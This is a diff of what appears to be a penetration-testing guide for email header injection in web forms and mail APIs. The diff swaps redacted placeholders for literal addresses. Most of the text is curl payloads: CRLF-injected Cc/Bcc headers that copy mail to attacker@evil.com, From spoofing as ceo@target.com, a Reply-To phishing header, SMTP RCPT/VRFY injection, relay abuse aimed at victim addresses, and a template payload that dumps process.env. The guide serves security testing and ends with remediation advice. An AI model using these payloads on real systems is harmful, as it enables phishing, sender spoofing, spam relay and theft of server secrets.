@@ -39,62 +39,62 @@ description: Tests web application email functionality (contact forms, password 
 
 # Test basic functionality first
 curl -X POST http://target.com/contact \
-  -d "name=Test&email=<EMAIL-REDACTED>&subject=Hello&message=Test message"
+  -d "name=Test&email=test@test.com&subject=Hello&message=Test message"
 ```
 
 ### Step 2 — Test for CRLF Header Injection
 ```bash
 # Inject additional email headers via CRLF in the email field
 curl -X POST http://target.com/contact \
-  -d "name=Test&email=<EMAIL-REDACTED>%0ACc:<EMAIL-REDACTED>&message=Test"
+  -d "name=Test&email=test@test.com%0ACc:attacker@evil.com&message=Test"
 
 # Inject BCC header
 curl -X POST http://target.com/contact \
-  -d "name=Test&email=<EMAIL-REDACTED>%0ABcc:<EMAIL-REDACTED>&message=Test"
+  -d "name=Test&email=test@test.com%0ABcc:attacker@evil.com&message=Test"
 
 # Inject via the name field
 curl -X POST http://target.com/contact \
-  -d "name=Test%0ACc:<EMAIL-REDACTED>&email=<EMAIL-REDACTED>&message=Test"
+  -d "name=Test%0ACc:attacker@evil.com&email=test@test.com&message=Test"
 
 # Inject via subject field
 curl -X POST http://target.com/contact \
-  -d "name=Test&email=<EMAIL-REDACTED>&subject=Hello%0ABcc:<EMAIL-REDACTED>&message=Test"
+  -d "name=Test&email=test@test.com&subject=Hello%0ABcc:attacker@evil.com&message=Test"
 
 # Try different CRLF encoding variants
 # %0D%0A (CRLF)
 curl -X POST http://target.com/contact \
-  -d "email=<EMAIL-REDACTED>%0D%0ACc:<EMAIL-REDACTED>"
+  -d "email=test@test.com%0D%0ACc:attacker@evil.com"
 
 # %0A (LF only)
 curl -X POST http://target.com/contact \
-  -d "email=<EMAIL-REDACTED>%0ACc:<EMAIL-REDACTED>"
+  -d "email=test@test.com%0ACc:attacker@evil.com"
 
 # %0D (CR only)
 curl -X POST http://target.com/contact \
-  -d "email=<EMAIL-REDACTED>%0DCc:<EMAIL-REDACTED>"
+  -d "email=test@test.com%0DCc:attacker@evil.com"
 
 # Double encoding
 curl -X POST http://target.com/contact \
-  -d "email=<EMAIL-REDACTED>%250ACc:<EMAIL-REDACTED>"
+  -d "email=test@test.com%250ACc:attacker@evil.com"
 ```
 
 ### Step 3 — Inject Custom Email Content
 ```bash
 # Override email body by injecting Content-Type and body
 curl -X POST http://target.com/contact \
-  -d "email=<EMAIL-REDACTED>%0AContent-Type:text/html%0A%0A<h1>Phishing</h1>"
+  -d "email=test@test.com%0AContent-Type:text/html%0A%0A<h1>Phishing</h1>"
 
 # Inject additional MIME parts
 curl -X POST http://target.com/contact \
-  -d "email=<EMAIL-REDACTED>%0AContent-Type:multipart/mixed;boundary=boundary123%0A--boundary123%0AContent-Type:text/html%0A%0A<script>alert(1)</script>"
+  -d "email=test@test.com%0AContent-Type:multipart/mixed;boundary=boundary123%0A--boundary123%0AContent-Type:text/html%0A%0A<script>alert(1)</script>"
 
 # Override From header for email spoofing
 curl -X POST http://target.com/contact \
-  -d "email=<EMAIL-REDACTED>%0AFrom:<EMAIL-REDACTED>"
+  -d "email=test@test.com%0AFrom:ceo@target.com"
 
 # Inject Reply-To for phishing
 curl -X POST http://target.com/contact \
-  -d "email=<EMAIL-REDACTED>%0AReply-To:<EMAIL-REDACTED>"
+  -d "email=test@test.com%0AReply-To:attacker@evil.com"
 ```
 
 ### Step 4 — Test IMAP/SMTP Injection
@@ -105,15 +105,15 @@ curl -X POST http://target.com/webmail/search \
 
 # SMTP command injection
 curl -X POST http://target.com/api/send \
-  -d "to=<EMAIL-REDACTED>%0ARCPT TO:<EMAIL-REDACTED>"
+  -d "to=test@test.com%0ARCPT TO:attacker@evil.com"
 
 # SMTP VRFY command injection
 curl -X POST http://target.com/api/verify \
-  -d "email=<EMAIL-REDACTED>%0AVRFY admin"
+  -d "email=test@test.com%0AVRFY admin"
 
 # Test SMTP relay abuse
 curl -X POST http://target.com/contact \
-  -d "email=<EMAIL-REDACTED>%0ATo:<EMAIL-REDACTED>%0ATo:<EMAIL-REDACTED>%0ATo:<EMAIL-REDACTED>"
+  -d "email=test@test.com%0ATo:victim1@target.com%0ATo:victim2@target.com%0ATo:victim3@target.com"
 ```
 
 ### Step 5 — Test JSON-Based Email APIs
@@ -121,23 +121,23 @@ curl -X POST http://target.com/contact \
 # JSON API header injection
 curl -X POST http://target.com/api/send-email \
   -H "Content-Type: application/json" \
-  -d '{"to":"<EMAIL-REDACTED>\nCc:<EMAIL-REDACTED>","subject":"Test","body":"Test"}'
+  -d '{"to":"test@test.com\nCc:attacker@evil.com","subject":"Test","body":"Test"}'
 
 # Array injection for multiple recipients
 curl -X POST http://target.com/api/send-email \
   -H "Content-Type: application/json" \
-  -d '{"to":["<EMAIL-REDACTED>","<EMAIL-REDACTED>"],"subject":"Test","body":"Test"}'
+  -d '{"to":["test@test.com","attacker@evil.com"],"subject":"Test","body":"Test"}'
 
 # Template injection in email body
 curl -X POST http://target.com/api/send-email \
   -H "Content-Type: application/json" \
-  -d '{"to":"<EMAIL-REDACTED>","subject":"Test","body":"{{constructor.constructor(\"return process.env\")()}}"}'
+  -d '{"to":"test@test.com","subject":"Test","body":"{{constructor.constructor(\"return process.env\")()}}"}'
 ```
 
 ### Step 6 — Validate Findings
 ```bash
 # Check if injected CC/BCC emails were received
-# Monitor <EMAIL-REDACTED> inbox for received copies
+# Monitor attacker@evil.com inbox for received copies
 
 # Verify header injection via email raw source
 # In received email, check "View Original" or "Show Headers"
@@ -194,9 +194,9 @@ curl -X POST http://target.com/api/send-email \
 ### Findings
 | # | Field | Payload | Result | Severity |
 |---|-------|---------|--------|----------|
-| 1 | email | <EMAIL-REDACTED>%0ACc:<EMAIL-REDACTED> | CC header injected | High |
-| 2 | email | <EMAIL-REDACTED>%0ABcc:<EMAIL-REDACTED> | BCC header injected | High |
-| 3 | name | Test%0AFrom:<EMAIL-REDACTED> | From spoofing | Medium |
+| 1 | email | test@test.com%0ACc:evil@evil.com | CC header injected | High |
+| 2 | email | test@test.com%0ABcc:evil@evil.com | BCC header injected | High |
+| 3 | name | Test%0AFrom:ceo@target.com | From spoofing | Medium |
 
 ### Remediation
 - Validate email addresses with strict regex rejecting newline characters
